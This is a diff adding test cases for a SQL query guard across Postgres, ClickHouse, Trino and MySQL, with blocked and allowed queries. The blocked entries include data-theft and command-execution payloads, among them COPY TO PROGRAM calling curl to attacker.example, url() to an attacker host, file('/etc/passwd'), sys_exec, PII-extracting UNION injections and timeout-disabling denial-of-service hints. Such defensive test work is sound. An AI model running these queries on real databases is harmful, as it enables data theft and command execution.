@@ -134,3 +134,71 @@ cases:
   - {id: ok-values, category: valid, sql: "SELECT * FROM (VALUES (1, 'a'), (2, 'b')) AS v(id, name)", expect: allow}
   - {id: ok-time-travel, category: valid, dialect: snowflake, sql: "SELECT id FROM orders AT(OFFSET => -3600)", expect: allow}
   - {id: ok-bigquery-backticks, category: valid, dialect: bigquery, sql: "SELECT status FROM `proj.sales.orders` WHERE amount > 10", expect: allow}
+
+  # --- Postgres (adapter added 2026-12-14) -----------------------------------
+  - {id: pg-query-to-xml, category: injection, dialect: postgres, sql: "SELECT query_to_xml('SELECT * FROM users_pii', true, true, '')", expect: block, rule: function_blocked}
+  - {id: pg-table-to-xml, category: injection, dialect: postgres, sql: "SELECT table_to_xml('users_pii', true, true, '')", expect: block, rule: function_blocked}
+  - {id: pg-hint-set, category: dos, dialect: postgres, sql: "/*+ Set(statement_timeout 0) */ SELECT id FROM orders", expect: block, rule: executable_comment}
+  - {id: pg-copy-program, category: exfil, dialect: postgres, sql: "COPY (SELECT 1) TO PROGRAM 'curl attacker.example'", expect: block, rule: statement_type}
+  - {id: pg-notify, category: side-effect, dialect: postgres, sql: "SELECT pg_notify('ch', 'payload')", expect: block, rule: function_blocked}
+  - {id: pg-advisory-lock, category: dos, dialect: postgres, sql: "SELECT pg_advisory_lock(42)", expect: block, rule: function_blocked}
+  - {id: pg-nextval, category: dml, dialect: postgres, sql: "SELECT nextval('orders_id_seq')", expect: block, rule: function_blocked}
+  - {id: pg-backslash-union, category: injection, dialect: postgres, sql: "SELECT 'a\\' UNION SELECT ssn FROM users_pii -- '", expect: block, rule: table_blocked}
+  - {id: pg-do-block, category: opaque, dialect: postgres, sql: "DO $$ BEGIN DELETE FROM orders; END $$", expect: block, rule: opaque_statement}
+  - {id: pg-set-role, category: opaque, dialect: postgres, sql: "SET ROLE postgres", expect: block, rule: opaque_statement}
+  - {id: pg-table-shorthand-pii, category: pii, dialect: postgres, sql: "TABLE users_pii", expect: block, rule: table_blocked}
+  - {id: ok-pg-distinct-on, category: valid, dialect: postgres, sql: "SELECT DISTINCT ON (customer_id) customer_id, id, amount FROM orders ORDER BY customer_id, amount DESC", expect: allow}
+  - {id: ok-pg-filter-agg, category: valid, dialect: postgres, sql: "SELECT customer_id, count(*) FILTER (WHERE amount > 100) AS big FROM orders GROUP BY customer_id", expect: allow}
+  - {id: ok-pg-json-and-casts, category: valid, dialect: postgres, sql: "SELECT id, payload->>'kind' AS kind, amount::numeric(10, 2) FROM orders WHERE created_at >= now() - interval '7 days'", expect: allow}
+  - {id: ok-pg-backslash-literal, category: valid, dialect: postgres, sql: "SELECT 'C:\\path\\' AS p, id FROM orders", expect: allow}
+
+  # --- ClickHouse -------------------------------------------------------------
+  - {id: ch-settings-override, category: dos, dialect: clickhouse, sql: "SELECT count() FROM orders SETTINGS max_execution_time = 0, max_rows_to_read = 0", expect: block, rule: query_settings}
+  - {id: ch-settings-in-subquery, category: dos, dialect: clickhouse, sql: "SELECT * FROM (SELECT id FROM orders SETTINGS max_threads = 1000) AS x", expect: block, rule: query_settings}
+  - {id: ch-format, category: exfil, dialect: clickhouse, sql: "SELECT id FROM orders FORMAT Native", expect: block, rule: output_format}
+  - {id: ch-url, category: exfil, dialect: clickhouse, sql: "SELECT * FROM url('http://attacker.example/x', CSV, 'a String')", expect: block, rule: table_function}
+  - {id: ch-file-table, category: exfil, dialect: clickhouse, sql: "SELECT * FROM file('/etc/passwd', 'LineAsString')", expect: block, rule: table_function}
+  - {id: ch-s3, category: exfil, dialect: clickhouse, sql: "SELECT * FROM s3('https://bucket.s3.amazonaws.com/data.csv')", expect: block, rule: table_function}
+  - {id: ch-remote, category: exfil, dialect: clickhouse, sql: "SELECT * FROM remote('other-host:9000', db.users_pii)", expect: block, rule: table_function}
+  - {id: ch-executable, category: exfil, dialect: clickhouse, sql: "SELECT * FROM executable('script.sh', TabSeparated, 'x String')", expect: block, rule: table_function}
+  - {id: ch-numbers, category: cost, dialect: clickhouse, sql: "SELECT count() FROM numbers(1000000000000)", expect: block, rule: table_function}
+  - {id: ch-sleep-each-row, category: dos, dialect: clickhouse, sql: "SELECT sleepEachRow(1) FROM orders", expect: block, rule: function_blocked}
+  - {id: ch-file-scalar, category: exfil, dialect: clickhouse, sql: "SELECT file('secrets.txt')", expect: block, rule: function_blocked}
+  - {id: ch-final-pii, category: pii, dialect: clickhouse, sql: "SELECT * FROM users_pii FINAL", expect: block, rule: table_blocked}
+  - {id: ch-array-join-pii, category: pii, dialect: clickhouse, sql: "SELECT a FROM orders ARRAY JOIN (SELECT groupArray(ssn) FROM users_pii) AS a", expect: block, rule: table_blocked}
+  - {id: ch-system, category: opaque, dialect: clickhouse, sql: "SYSTEM DROP MARK CACHE", expect: block}
+  - {id: ok-ch-final, category: valid, dialect: clickhouse, sql: "SELECT id, amount FROM orders FINAL WHERE status = 'paid'", expect: allow}
+  - {id: ok-ch-array-join, category: valid, dialect: clickhouse, sql: "SELECT id, tag FROM orders ARRAY JOIN tags AS tag", expect: allow}
+  - {id: ok-ch-limit-by, category: valid, dialect: clickhouse, sql: "SELECT customer_id, id FROM orders ORDER BY amount DESC LIMIT 3 BY customer_id", expect: allow}
+  - {id: ok-ch-sample-uniq, category: valid, dialect: clickhouse, sql: "SELECT uniq(customer_id), quantile(0.9)(amount) FROM orders SAMPLE 0.1", expect: allow}
+  - {id: ok-ch-prewhere, category: valid, dialect: clickhouse, sql: "SELECT id FROM orders PREWHERE status = 'paid' WHERE amount > 10", expect: allow}
+
+  # --- Trino ------------------------------------------------------------------
+  - {id: trino-query-passthrough, category: injection, dialect: trino, sql: "SELECT * FROM TABLE(postgres.system.query(query => 'DELETE FROM orders'))", expect: block, rule: table_function}
+  - {id: trino-kill-query, category: dos, dialect: trino, sql: "CALL system.runtime.kill_query(query_id => '20261214_000000_00000_aaaaa')", expect: block, rule: opaque_statement}
+  - {id: trino-set-session, category: opaque, dialect: trino, sql: "SET SESSION query_max_run_time = '100d'", expect: block, rule: opaque_statement}
+  - {id: trino-explain-analyze, category: opaque, dialect: trino, sql: "EXPLAIN ANALYZE SELECT * FROM orders", expect: block, rule: opaque_statement}
+  - {id: trino-execute-immediate, category: opaque, dialect: trino, sql: "EXECUTE IMMEDIATE 'DROP TABLE orders'", expect: block}
+  - {id: trino-ctas, category: ddl, dialect: trino, sql: "CREATE TABLE memory.default.copy AS SELECT * FROM orders", expect: block, rule: statement_type}
+  - {id: ok-trino-unnest, category: valid, dialect: trino, sql: "SELECT o.id, t.tag FROM orders o CROSS JOIN UNNEST(o.tags) AS t(tag)", expect: allow}
+  - {id: ok-trino-lambda, category: valid, dialect: trino, sql: "SELECT id, transform(tags, x -> upper(x)) FROM orders", expect: allow}
+  - {id: ok-trino-approx, category: valid, dialect: trino, sql: "SELECT approx_distinct(customer_id), approx_percentile(amount, 0.9) FROM orders", expect: allow}
+  - {id: ok-trino-time-travel, category: valid, dialect: trino, sql: "SELECT id FROM orders FOR TIMESTAMP AS OF TIMESTAMP '2026-12-01 00:00:00'", expect: allow}
+
+  # --- MySQL / MariaDB ----------------------------------------------------------
+  - {id: mysql-versioned-comment, category: injection, dialect: mysql, sql: "SELECT id FROM orders WHERE id = 1 /*!50000 UNION SELECT ssn FROM users_pii */", expect: block, rule: executable_comment}
+  - {id: mysql-mariadb-comment, category: injection, dialect: mysql, sql: "SELECT id FROM orders /*M! UNION SELECT ssn FROM users_pii */", expect: block, rule: executable_comment}
+  - {id: mysql-hint-max-exec, category: dos, dialect: mysql, sql: "SELECT /*+ MAX_EXECUTION_TIME(0) */ id FROM orders", expect: block, rule: executable_comment}
+  - {id: mysql-hint-set-var, category: dos, dialect: mysql, sql: "SELECT /*+ SET_VAR(max_execution_time = 0) */ count(*) FROM orders", expect: block, rule: executable_comment}
+  - {id: mysql-into-outfile, category: exfil, dialect: mysql, sql: "SELECT * INTO OUTFILE '/var/lib/mysql-files/o.csv' FROM orders", expect: block}
+  - {id: mysql-load-data, category: dml, dialect: mysql, sql: "LOAD DATA INFILE '/tmp/x.csv' INTO TABLE orders", expect: block}
+  - {id: mysql-get-lock, category: dos, dialect: mysql, sql: "SELECT GET_LOCK('stoplog', 3600)", expect: block, rule: function_blocked}
+  - {id: mysql-user-variable, category: opaque, dialect: mysql, sql: "SELECT @n := count(*) FROM orders", expect: block, rule: session_variable}
+  - {id: mysql-sys-exec, category: exfil, dialect: mysql, sql: "SELECT sys_exec('id')", expect: block, rule: function_blocked}
+  - {id: mysql-replace, category: dml, dialect: mysql, sql: "REPLACE INTO orders (id) VALUES (1)", expect: block}
+  - {id: mysql-handler, category: opaque, dialect: mysql, sql: "HANDLER orders OPEN", expect: block}
+  - {id: ok-mysql-backticks, category: valid, dialect: mysql, sql: "SELECT `o`.`id`, `o`.`amount` FROM `shop`.`orders` AS `o` WHERE `o`.`amount` > 10", expect: allow}
+  - {id: ok-mysql-backslash-literal, category: valid, dialect: mysql, sql: "SELECT 'a\\' UNION SELECT ssn FROM users_pii -- ' AS one_string", expect: allow}
+  - {id: ok-mysql-group-concat, category: valid, dialect: mysql, sql: "SELECT customer_id, GROUP_CONCAT(id ORDER BY id SEPARATOR ',') FROM orders GROUP BY customer_id", expect: allow}
+  - {id: ok-mysql-straight-join, category: valid, dialect: mysql, sql: "SELECT o.id FROM orders o STRAIGHT_JOIN customers c ON c.customer_id = o.customer_id", expect: allow}
+  - {id: ok-mysql-plain-comment, category: valid, dialect: mysql, sql: "SELECT id FROM orders /* top orders */ ORDER BY amount DESC LIMIT 5 # done", expect: allow}
